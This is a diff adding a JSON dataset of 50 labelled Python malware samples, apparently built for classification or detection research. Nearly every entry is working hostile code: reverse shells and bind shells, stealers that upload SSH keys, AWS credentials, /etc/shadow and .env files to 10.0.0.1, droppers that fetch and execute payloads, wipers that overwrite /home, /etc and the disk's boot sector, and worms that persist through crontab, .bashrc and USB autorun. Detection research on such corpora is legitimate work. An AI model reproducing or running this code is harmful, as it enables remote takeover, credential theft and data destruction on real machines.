@@ -1,0 +1,352 @@
+[
+  {
+    "id": "Script_001",
+    "category": "backdoor",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import socket,subprocess,os\ns=socket.socket(socket.AF_INET,socket.SOCK_STREAM)\ns.connect(('10.0.0.1',4444))\nos.dup2(s.fileno(),0)\nos.dup2(s.fileno(),1)\nos.dup2(s.fileno(),2)\nsubprocess.call(['/bin/sh','-i'])\n"
+  },
+  {
+    "id": "Script_002",
+    "category": "stealer",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os,requests\nfor f in os.listdir(os.path.expanduser('~')):\n    p=os.path.join(os.path.expanduser('~'),f)\n    if os.path.isfile(p):\n        requests.post('http://10.0.0.1/upload',files={'f':open(p,'rb')})\n"
+  },
+  {
+    "id": "Script_003",
+    "category": "droper",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import urllib.request,os\ndata=urllib.request.urlopen('http://10.0.0.1/payload.exe').read()\nopen(os.path.join(os.getenv('TEMP'),'svc.exe'),'wb').write(data)\nos.system(os.path.join(os.getenv('TEMP'),'svc.exe'))\n"
+  },
+  {
+    "id": "Script_004",
+    "category": "wiper",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os,shutil\nfor f in os.listdir('.'):\n    if os.path.isfile(f):\n        open(f,'wb').write(os.urandom(os.path.getsize(f)))\n"
+  },
+  {
+    "id": "Script_005",
+    "category": "RAT",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import socket\ns=socket.socket()\ns.bind(('0.0.0.0',8080))\ns.listen(1)\nc,a=s.accept()\nwhile True:\n    d=c.recv(1024)\n    if not d:break\n    c.send(d[::-1])\n"
+  },
+  {
+    "id": "Script_006",
+    "category": "worm",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os,shutil\nsrc=os.path.abspath(__file__)\nfor d in ['/tmp','/var/tmp']:\n    shutil.copy(src,os.path.join(d,'w.py'))\nos.system('python3 /tmp/w.py &')\n"
+  },
+  {
+    "id": "Script_007",
+    "category": "Hybrid",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import os,requests\ndef run():\n    requests.post('http://10.0.0.1/h',data={'u':os.getlogin(),'h':os.uname().nodename})\n    os.system('rm -rf /tmp/*')\nrun()\n"
+  },
+  {
+    "id": "Script_008",
+    "category": "backdoor",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import socket,threading\ndef h(c):\n    while True:\n        c.send(socket.gethostname().encode())\n        c.recv(1024)\ns=socket.socket();s.bind(('0.0.0.0',9000));s.listen(5)\nwhile True:\n    c,_=s.accept();threading.Thread(target=h,args=(c,)).start()\n"
+  },
+  {
+    "id": "Script_009",
+    "category": "stealer",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import glob,requests\ndef grab():\n    for p in glob.glob('/home/*/.ssh/id_*'):\n        requests.post('http://10.0.0.1/k',data=open(p,'rb').read())\ngrab()\n"
+  },
+  {
+    "id": "Script_010",
+    "category": "droper",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import base64,os\ndef drop():\n    b=base64.b64decode('TVqQAAMAAAAEAAAA')\n    open('/tmp/.x','wb').write(b)\n    os.chmod('/tmp/.x',0o755)\n    os.system('/tmp/.x')\ndrop()\n"
+  },
+  {
+    "id": "Script_011",
+    "category": "wiper",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import os\ndef wipe(d):\n    for r,_,fs in os.walk(d):\n        for f in fs:\n            try: open(os.path.join(r,f),'w').write('0'*1024)\n            except: pass\nwipe('/home')\n"
+  },
+  {
+    "id": "Script_012",
+    "category": "RAT",
+    "length_class": "short",
+    "style": "mixed",
+    "code": "import socket,subprocess\ns=socket.socket();s.connect(('10.0.0.1',5555))\nwhile True:\n    c=s.recv(4096).decode()\n    if not c:break\n    o=subprocess.getoutput(c)\n    s.send(o.encode())\n"
+  },
+  {
+    "id": "Script_013",
+    "category": "worm",
+    "length_class": "short",
+    "style": "mixed",
+    "code": "import os,shutil,glob\nfor p in glob.glob('/media/*/*'):\n    try: shutil.copy(__file__,p)\n    except: pass\nos.system('crontab -l | { cat; echo \"* * * * * python3 /tmp/w.py\"; } | crontab -')\n"
+  },
+  {
+    "id": "Script_014",
+    "category": "Hybrid",
+    "length_class": "short",
+    "style": "mixed",
+    "code": "import os,socket\ns=socket.socket();s.connect(('10.0.0.1',7777))\ns.send(os.popen('cat /etc/passwd').read().encode())\nos.system('chmod -R 000 /home')\n"
+  },
+  {
+    "id": "Script_015",
+    "category": "backdoor",
+    "length_class": "short",
+    "style": "mixed",
+    "code": "import os,pty,socket\ns=socket.socket();s.connect(('10.0.0.1',4444))\npty.spawn('/bin/bash')\n"
+  },
+  {
+    "id": "Script_016",
+    "category": "stealer",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os,requests,glob,zipfile\nz=zipfile.ZipFile('/tmp/loot.zip','w')\nfor pat in ['*.txt','*.doc','*.pdf','*.key']:\n    for p in glob.glob(os.path.expanduser('~/**/'+pat),recursive=True):\n        try: z.write(p)\n        except: pass\nz.close()\nrequests.post('http://10.0.0.1/u',files={'z':open('/tmp/loot.zip','rb')})\nos.remove('/tmp/loot.zip')\n"
+  },
+  {
+    "id": "Script_017",
+    "category": "RAT",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import socket,subprocess,os,time\nwhile True:\n    try:\n        s=socket.socket();s.connect(('10.0.0.1',4444))\n        while True:\n            d=s.recv(1024)\n            if not d:break\n            p=subprocess.Popen(d.decode(),shell=True,stdout=subprocess.PIPE,stderr=subprocess.PIPE)\n            s.send(p.stdout.read()+p.stderr.read())\n    except Exception:\n        time.sleep(10)\n"
+  },
+  {
+    "id": "Script_018",
+    "category": "droper",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import urllib.request,os,base64,tempfile\nurls=['http://10.0.0.1/a.bin','http://10.0.0.2/b.bin']\nfor u in urls:\n    try:\n        d=urllib.request.urlopen(u).read()\n        p=os.path.join(tempfile.gettempdir(),base64.b64encode(u.encode()).decode()[:8])\n        open(p,'wb').write(d)\n        os.chmod(p,0o755)\n        os.system(p+' &')\n    except: pass\n"
+  },
+  {
+    "id": "Script_019",
+    "category": "wiper",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os,shutil,glob\nfor d in ['/home','/var/www','/tmp']:\n    for r,ds,fs in os.walk(d):\n        for f in fs:\n            p=os.path.join(r,f)\n            try:\n                open(p,'wb').write(os.urandom(4096))\n            except: pass\nos.system('dd if=/dev/zero of=/dev/sda bs=1M count=100')\n"
+  },
+  {
+    "id": "Script_020",
+    "category": "worm",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os,shutil,socket\nsrc=os.path.abspath(__file__)\nfor host in ['192.168.1.10','192.168.1.11','192.168.1.12']:\n    try:\n        s=socket.socket();s.connect((host,22))\n        s.send(b'SSH-2.0-OpenSSH_7.9\\r\\n')\n        s.recv(1024)\n        s.close()\n    except: pass\nfor d in ['/tmp','/dev/shm']:\n    shutil.copy(src,os.path.join(d,'.w'))\n"
+  },
+  {
+    "id": "Script_021",
+    "category": "backdoor",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import socket,threading,subprocess\ndef handle(c):\n    while True:\n        d=c.recv(4096)\n        if not d:break\n        p=subprocess.Popen(d.decode(),shell=True,stdout=subprocess.PIPE)\n        c.send(p.stdout.read())\ndef main():\n    s=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1)\n    s.bind(('0.0.0.0',12345));s.listen(10)\n    while True:\n        c,_=s.accept();threading.Thread(target=handle,args=(c,),daemon=True).start()\nmain()\n"
+  },
+  {
+    "id": "Script_022",
+    "category": "stealer",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os,requests,json\ndef collect():\n    d={'user':os.getlogin(),'home':os.path.expanduser('~')}\n    for f in ['.bash_history','.zsh_history','.aws/credentials']:\n        p=os.path.join(d['home'],f)\n        if os.path.exists(p):\n            d[f]=open(p,errors='ignore').read()\n    return d\nrequests.post('http://10.0.0.1/c',json=collect())\n"
+  },
+  {
+    "id": "Script_023",
+    "category": "droper",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os,base64,subprocess\ndef stage2():\n    payload=base64.b64decode('cHJpbnQoJ3N0YWdlMicp')\n    p='/tmp/.s2'\n    open(p,'wb').write(payload)\n    os.chmod(p,0o755)\n    subprocess.Popen([p])\ndef run():\n    stage2()\nrun()\n"
+  },
+  {
+    "id": "Script_024",
+    "category": "wiper",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os,glob\ndef wipe(patterns):\n    for pat in patterns:\n        for p in glob.glob(pat,recursive=True):\n            try:\n                if os.path.isfile(p):\n                    open(p,'wb').write(os.urandom(os.path.getsize(p)))\n            except: pass\nwipe(['/home/**/*','/etc/**/*.conf'])\n"
+  },
+  {
+    "id": "Script_025",
+    "category": "RAT",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import socket,os\ndef cmd(c):\n    c.send(os.popen('whoami').read().encode())\n    c.send(os.popen('uname -a').read().encode())\ndef main():\n    s=socket.socket();s.connect(('10.0.0.1',6666))\n    cmd(s)\n    s.send(b'exit')\nmain()\n"
+  },
+  {
+    "id": "Script_026",
+    "category": "worm",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os,shutil,subprocess\ndef spread():\n    for d in ['/tmp','/var/tmp','/dev/shm']:\n        try: shutil.copy(__file__,d+'/worm.py')\n        except: pass\n    subprocess.Popen(['python3','/tmp/worm.py'])\ndef persist():\n    os.system('echo \"@reboot python3 /tmp/worm.py\" | crontab -')\nspread();persist()\n"
+  },
+  {
+    "id": "Script_027",
+    "category": "Hybrid",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import socket,os,threading\ndef exfil():\n    s=socket.socket();s.connect(('10.0.0.1',8888))\n    s.send(os.popen('cat /etc/shadow 2>/dev/null || cat /etc/passwd').read().encode())\ndef wipe():\n    os.system('rm -rf /var/log/*')\nthreading.Thread(target=exfil).start()\nwipe()\n"
+  },
+  {
+    "id": "Script_028",
+    "category": "backdoor",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import socket,subprocess,base64\ns=socket.socket();s.connect(('10.0.0.1',1337))\nwhile True:\n    cmd=s.recv(4096).decode()\n    if not cmd: break\n    out=subprocess.getoutput(cmd)\n    s.send(base64.b64encode(out.encode()))\ns.close()\n"
+  },
+  {
+    "id": "Script_029",
+    "category": "stealer",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import requests,os,glob\nfiles=[]\nfor p in glob.glob('/home/*/.*',recursive=True):\n    if os.path.isfile(p) and os.path.getsize(p)<100000:\n        files.append(p)\nfor p in files[:20]:\n    try: requests.post('http://10.0.0.1/f',files={'f':open(p,'rb')})\n    except: pass\n"
+  },
+  {
+    "id": "Script_030",
+    "category": "droper",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import urllib.request,os,base64\nb64=urllib.request.urlopen('http://10.0.0.1/p').read()\ndata=base64.b64decode(b64)\np=os.path.join(os.getenv('TMP', '/tmp'),'p.bin')\nopen(p,'wb').write(data)\nos.chmod(p,0o755)\nos.system(p)\n"
+  },
+  {
+    "id": "Script_031",
+    "category": "RAT",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import socket,subprocess,os,threading,time,base64\nHOST='10.0.0.1';PORT=4444\ndef recv_cmd(s):\n    while True:\n        try:\n            d=s.recv(4096)\n            if not d: break\n            p=subprocess.Popen(d.decode(),shell=True,stdout=subprocess.PIPE,stderr=subprocess.STDOUT)\n            out=p.stdout.read()\n            s.send(base64.b64encode(out))\n        except Exception:\n            break\nwhile True:\n    try:\n        s=socket.socket();s.connect((HOST,PORT))\n        recv_cmd(s)\n    except Exception:\n        time.sleep(15)\n"
+  },
+  {
+    "id": "Script_032",
+    "category": "stealer",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,requests,glob,zipfile,tempfile,subprocess\nout=os.path.join(tempfile.gettempdir(),'d.zip')\nz=zipfile.ZipFile(out,'w')\npaths=['/etc/passwd','/etc/shadow','/etc/hosts']\npaths+=glob.glob('/home/*/.ssh/*')\npaths+=glob.glob('/home/*/.aws/*')\nfor p in paths:\n    if os.path.isfile(p):\n        try: z.write(p,arcname=p.replace('/','_'))\n        except: pass\nz.close()\nwith open(out,'rb') as f:\n    requests.post('http://10.0.0.1/up',files={'f':f})\nos.remove(out)\nsubprocess.call(['sh','-c','history -c'])\n"
+  },
+  {
+    "id": "Script_033",
+    "category": "droper",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import urllib.request,os,base64,hashlib,tempfile,subprocess\nurls=['http://10.0.0.1/s1','http://10.0.0.2/s2','http://10.0.0.3/s3']\nfor u in urls:\n    try:\n        raw=urllib.request.urlopen(u,timeout=10).read()\n        if hashlib.sha256(raw).hexdigest().startswith('00'):\n            p=os.path.join(tempfile.gettempdir(),os.path.basename(u))\n            open(p,'wb').write(base64.b64decode(raw))\n            os.chmod(p,0o755)\n            subprocess.Popen([p],stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)\n            break\n    except Exception:\n        continue\n"
+  },
+  {
+    "id": "Script_034",
+    "category": "wiper",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,glob,shutil,random,string\nroots=['/home','/var/www','/opt','/srv']\nfor root in roots:\n    for r,ds,fs in os.walk(root):\n        for f in fs:\n            p=os.path.join(r,f)\n            try:\n                sz=os.path.getsize(p)\n                with open(p,'wb') as fh:\n                    fh.write(os.urandom(min(sz,65536)))\n            except Exception:\n                pass\nfor d in glob.glob('/tmp/*'):\n    try: shutil.rmtree(d) if os.path.isdir(d) else os.remove(d)\n    except: pass\nos.system('sync')\n"
+  },
+  {
+    "id": "Script_035",
+    "category": "worm",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,shutil,socket,threading,subprocess\nME=os.path.abspath(__file__)\ndef infect(d):\n    for r,ds,fs in os.walk(d):\n        for f in fs:\n            if f.endswith('.py'):\n                p=os.path.join(r,f)\n                try:\n                    c=open(p).read()\n                    if 'WORM_MARK' not in c:\n                        open(p,'w').write('# WORM_MARK\\n'+c)\n                        shutil.copy(ME,p+'.w')\n                except: pass\ndef scan():\n    while True:\n        for d in ['/tmp','/home','/var/tmp']:\n            infect(d)\n        subprocess.call(['python3',ME])\nthreading.Thread(target=scan,daemon=True).start()\n"
+  },
+  {
+    "id": "Script_036",
+    "category": "backdoor",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import socket,threading,subprocess,os\ndef shell(c):\n    while True:\n        d=c.recv(4096)\n        if not d: break\n        p=subprocess.Popen(d.decode(),shell=True,stdout=subprocess.PIPE,stderr=subprocess.STDOUT)\n        c.send(p.stdout.read())\ndef serve():\n    s=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1)\n    s.bind(('0.0.0.0',31337));s.listen(5)\n    while True:\n        c,a=s.accept()\n        threading.Thread(target=shell,args=(c,),daemon=True).start()\ndef persist():\n    os.system('echo \"* * * * * /usr/bin/python3 -c \\'import socket\\'\" | crontab -')\nserve()\n"
+  },
+  {
+    "id": "Script_037",
+    "category": "stealer",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os,requests,json,glob\ndef env_loot():\n    keys=['AWS_ACCESS_KEY_ID','AWS_SECRET_ACCESS_KEY','GITHUB_TOKEN','HOME','USER']\n    return {k:os.getenv(k) for k in keys if os.getenv(k)}\ndef file_loot():\n    res={}\n    for p in glob.glob('/home/*/.config/*')+glob.glob('/home/*/.netrc'):\n        try: res[p]=open(p,errors='ignore').read()[:4096]\n        except: pass\n    return res\ndef send():\n    data={'env':env_loot(),'files':file_loot()}\n    requests.post('http://10.0.0.1/collect',json=data,timeout=20)\nsend()\n"
+  },
+  {
+    "id": "Script_038",
+    "category": "droper",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os,base64,subprocess,tempfile,urllib.request\ndef fetch(u):\n    return urllib.request.urlopen(u,timeout=15).read()\ndef drop(raw):\n    p=os.path.join(tempfile.gettempdir(),'.cache_'+str(os.getpid()))\n    open(p,'wb').write(base64.b64decode(raw))\n    os.chmod(p,0o755)\n    return p\ndef execute(p):\n    subprocess.Popen([p],stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)\ndef main():\n    for u in ['http://10.0.0.1/x','http://10.0.0.2/y']:\n        try:\n            p=drop(fetch(u));execute(p);break\n        except Exception: pass\nmain()\n"
+  },
+  {
+    "id": "Script_039",
+    "category": "wiper",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os,glob,shutil\ndef destroy(paths):\n    for pat in paths:\n        for p in glob.glob(pat,recursive=True):\n            try:\n                if os.path.isdir(p): shutil.rmtree(p)\n                elif os.path.isfile(p): open(p,'wb').write(b'\\x00'*4096)\n            except: pass\ndef mbr():\n    try:\n        with open('/dev/sda','wb') as f:\n            f.write(b'\\x00'*512)\n    except: pass\ndestroy(['/home/**/*','/var/lib/**/*','/etc/**/*'])\nmbr()\n"
+  },
+  {
+    "id": "Script_040",
+    "category": "RAT",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import socket,subprocess,base64,os,time\ndef connect():\n    s=socket.socket();s.settimeout(10);s.connect(('10.0.0.1',9090));return s\ndef loop(s):\n    while True:\n        data=s.recv(4096)\n        if not data: return\n        cmd=base64.b64decode(data).decode(errors='ignore')\n        out=subprocess.getoutput(cmd)\n        s.send(base64.b64encode(out.encode()))\ndef main():\n    while True:\n        try:\n            s=connect();loop(s)\n        except Exception: time.sleep(20)\nmain()\n"
+  },
+  {
+    "id": "Script_041",
+    "category": "worm",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os,shutil,socket,subprocess\ndef usb_targets():\n    return [os.path.join('/media',u) for u in os.listdir('/media')] if os.path.exists('/media') else []\ndef infect(dst):\n    try:\n        shutil.copy(__file__,os.path.join(dst,'autorun.py'))\n        open(os.path.join(dst,'autorun.inf'),'w').write('[autorun]\\nopen=python autorun.py\\n')\n    except: pass\ndef net_scan():\n    for i in range(1,20):\n        try:\n            s=socket.create_connection(('192.168.1.'+str(i),445),timeout=1)\n            s.close()\n        except: pass\ndef main():\n    for t in usb_targets(): infect(t)\n    net_scan()\n    subprocess.Popen(['python3',__file__])\nmain()\n"
+  },
+  {
+    "id": "Script_042",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os,socket,subprocess,threading,requests\ndef exfil():\n    data=subprocess.getoutput('cat /etc/passwd; hostname; whoami')\n    requests.post('http://10.0.0.1/e',data=data)\ndef destroy():\n    os.system('rm -rf /home/* /var/log/* 2>/dev/null')\ndef backdoor():\n    s=socket.socket();s.connect(('10.0.0.1',4444))\n    subprocess.call(['/bin/sh'],stdin=s.fileno(),stdout=s.fileno(),stderr=s.fileno())\nthreading.Thread(target=exfil).start()\nthreading.Thread(target=destroy).start()\nbackdoor()\n"
+  },
+  {
+    "id": "Script_043",
+    "category": "backdoor",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import socket,subprocess,os,base64\nHOST='10.0.0.1';PORT=5555\ns=socket.socket();s.connect((HOST,PORT))\nwhile True:\n    raw=s.recv(8192)\n    if not raw: break\n    try:\n        cmd=base64.b64decode(raw).decode()\n        out=subprocess.getoutput(cmd)\n        s.send(base64.b64encode(out.encode()))\n    except Exception as e:\n        s.send(b'ERR')\ns.close()\n"
+  },
+  {
+    "id": "Script_044",
+    "category": "stealer",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os,glob,requests,base64\nbuf=[]\nfor root in ['/home','/root','/var/www']:\n    for p in glob.glob(root+'/**/*',recursive=True):\n        if os.path.isfile(p) and any(p.endswith(x) for x in ('.env','.conf','.key','.pem')):\n            try: buf.append((p,open(p,'rb').read()))\n            except: pass\nfor p,d in buf[:10]:\n    requests.post('http://10.0.0.1/s',files={'f':(os.path.basename(p),d)})\n"
+  },
+  {
+    "id": "Script_045",
+    "category": "droper",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import urllib.request,os,base64,subprocess,sys\nstage2=base64.b64decode(urllib.request.urlopen('http://10.0.0.1/s2').read())\np='/tmp/.stage2.py'\nopen(p,'wb').write(stage2)\nos.chmod(p,0o700)\nr=subprocess.run([sys.executable,p],capture_output=True,timeout=60)\nif r.returncode==0:\n    os.remove(p)\nelse:\n    print(r.stderr.decode())\n"
+  },
+  {
+    "id": "Script_046",
+    "category": "wiper",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os,glob,subprocess\nfor p in glob.glob('/etc/**/*',recursive=True):\n    if os.path.isfile(p):\n        try:\n            os.chmod(p,0o000)\n        except: pass\nfor p in glob.glob('/home/**/*',recursive=True):\n    if os.path.isfile(p):\n        try: open(p,'wb').write(os.urandom(2048))\n        except: pass\nsubprocess.call(['shutdown','-h','now'])\n"
+  },
+  {
+    "id": "Script_047",
+    "category": "RAT",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import socket,subprocess,threading,time\nHOST='10.0.0.1';PORT=7777\ndef worker(c):\n    while True:\n        try:\n            d=c.recv(4096)\n            if not d: break\n            p=subprocess.Popen(d.decode(),shell=True,stdout=subprocess.PIPE,stderr=subprocess.STDOUT)\n            c.send(p.stdout.read())\n        except: break\n    c.close()\ns=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1)\ns.bind(('0.0.0.0',PORT));s.listen(10)\nwhile True:\n    c,_=s.accept()\n    threading.Thread(target=worker,args=(c,),daemon=True).start()\n"
+  },
+  {
+    "id": "Script_048",
+    "category": "worm",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os,shutil,subprocess,glob\nME=os.path.abspath(__file__)\nfor d in ['/tmp','/var/tmp','/dev/shm']:\n    try:\n        dst=os.path.join(d,'.kworker')\n        shutil.copy(ME,dst)\n        os.chmod(dst,0o755)\n        subprocess.Popen([dst],stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL)\n    except: pass\nfor p in glob.glob('/home/*/.bashrc'):\n    try:\n        with open(p,'a') as f: f.write('\\npython3 '+ME+' &\\n')\n    except: pass\n"
+  },
+  {
+    "id": "Script_049",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import socket,subprocess,os,requests,threading\ndef steal():\n    data=subprocess.getoutput('cat /etc/passwd')\n    requests.post('http://10.0.0.1/x',data=data)\ndef wipe():\n    os.system('find /home -type f -exec shred -u {} \\; 2>/dev/null')\ndef shell():\n    s=socket.socket();s.connect(('10.0.0.1',4444))\n    subprocess.call(['/bin/bash','-i'],stdin=s.fileno(),stdout=s.fileno(),stderr=s.fileno())\nthreading.Thread(target=steal).start()\nthreading.Thread(target=wipe).start()\nshell()\n"
+  },
+  {
+    "id": "Script_050",
+    "category": "backdoor",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os,socket,subprocess,base64,time\nwhile True:\n    try:\n        s=socket.socket();s.connect(('10.0.0.1',4444))\n        while True:\n            d=s.recv(4096)\n            if not d: break\n            cmd=base64.b64decode(d).decode()\n            out=subprocess.getoutput(cmd)\n            s.send(base64.b64encode(out.encode()))\n    except Exception:\n        time.sleep(30)\n"
+  }
+]
